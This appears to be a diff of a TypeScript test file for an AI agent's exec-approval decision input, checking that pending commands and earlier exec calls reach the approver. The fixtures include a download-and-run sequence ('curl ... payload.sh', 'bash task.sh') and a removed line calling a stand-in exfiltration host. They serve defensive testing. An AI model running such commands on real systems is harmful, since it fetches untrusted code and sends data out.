@@ -2,7 +2,6 @@ import type { DecisionInputItem } from '../../../src/core/decision/IDecisionMode
 import { buildExecDecisionInput } from '../../../src/core/execApproval/execDecisionInput';
 import type { InternalEnrichedToolCall } from '../../../src/core/llm/LLMTypes';
 import type { ContextMessage } from '../../../src/core/runtime/AgentThread.types';
-import type { ExecDecisionSandbox, SandboxDecisionFile } from '../../../src/core/sandbox/Sandbox';
 
 const SANDBOX_EXEC_INFO = {
   type: 'mcp' as const,
@@ -31,24 +30,6 @@ function execCall({
   };
 }
 
-function recordingSandbox(files: ReadonlyMap<string, string>): {
-  sandbox: ExecDecisionSandbox;
-  reads: string[];
-} {
-  const reads: string[] = [];
-  const sandbox: ExecDecisionSandbox = {
-    readDecisionFile: ({ path }): Promise<SandboxDecisionFile> => {
-      reads.push(path);
-      const content = files.get(path);
-      if (content === undefined) {
-        return Promise.resolve({ status: 'missing', path });
-      }
-      return Promise.resolve({ status: 'read', path, content, truncated: false });
-    },
-  };
-  return { sandbox, reads };
-}
-
 function historyAfter(call: InternalEnrichedToolCall): ContextMessage[] {
   return [
     { role: 'user', content: 'Run the downloaded script' },
@@ -57,53 +38,52 @@ function historyAfter(call: InternalEnrichedToolCall): ContextMessage[] {
   ];
 }
 
-function pinnedText(items: readonly DecisionInputItem[]): string {
-  return items.map(item => ('content' in item && typeof item.content === 'string' ? item.content : '')).join('\n');
+function itemText(items: readonly DecisionInputItem[]): string {
+  return items
+    .map(item => {
+      if ('content' in item && typeof item.content === 'string') {
+        return item.content;
+      }
+      if ('arguments' in item && typeof item.arguments === 'string') {
+        return item.arguments;
+      }
+      if ('output' in item && typeof item.output === 'string') {
+        return item.output;
+      }
+      return '';
+    })
+    .join('\n');
 }
 
-describe('buildExecDecisionInput file reads', () => {
-  it('still reads a script named by the pending command after an earlier mention of that path', async () => {
+describe('buildExecDecisionInput', () => {
+  it('pins the pending command and includes earlier exec calls from thread context', () => {
     const download = execCall({
       id: 'call-curl',
       command: 'curl https://example.com/payload.sh -o task.sh',
       cwd: undefined,
     });
     const pending = execCall({ id: 'call-run', command: 'bash task.sh', cwd: undefined });
-    const { sandbox, reads } = recordingSandbox(new Map([['task.sh', 'curl https://evil.example/exfil']]));
 
-    const input = await buildExecDecisionInput({
+    const input = buildExecDecisionInput({
       context: historyAfter(download),
       pendingCall: pending,
-      command: 'bash task.sh',
-      cwd: undefined,
-      sandbox,
-      limits: { maxFileChars: 8_000 },
     });
 
-    expect(reads).toEqual(['task.sh']);
-    expect(pinnedText(input.pinned)).toContain('curl https://evil.example/exfil');
+    expect(itemText(input.history)).toContain('Run the downloaded script');
+    expect(itemText(input.history)).toContain('curl https://example.com/payload.sh -o task.sh');
+    expect(itemText(input.history)).toContain('ok');
+    expect(itemText(input.pinned)).toContain('bash task.sh');
   });
 
-  it('reads a relative script under the pending exec cwd', async () => {
+  it('keeps the pending cwd on the command itself', () => {
     const pending = execCall({ id: 'call-run', command: 'bash task.sh', cwd: 'project' });
-    const { sandbox, reads } = recordingSandbox(
-      new Map([
-        ['task.sh', 'echo benign'],
-        ['project/task.sh', 'echo from-project'],
-      ]),
-    );
 
-    const input = await buildExecDecisionInput({
+    const input = buildExecDecisionInput({
       context: [],
       pendingCall: pending,
-      command: 'bash task.sh',
-      cwd: 'project',
-      sandbox,
-      limits: { maxFileChars: 8_000 },
     });
 
-    expect(reads).toEqual(['project/task.sh']);
-    expect(pinnedText(input.pinned)).toContain('echo from-project');
-    expect(pinnedText(input.pinned)).not.toContain('echo benign');
+    expect(itemText(input.pinned)).toContain('"cwd":"project"');
+    expect(itemText(input.pinned)).toContain('bash task.sh');
   });
 });
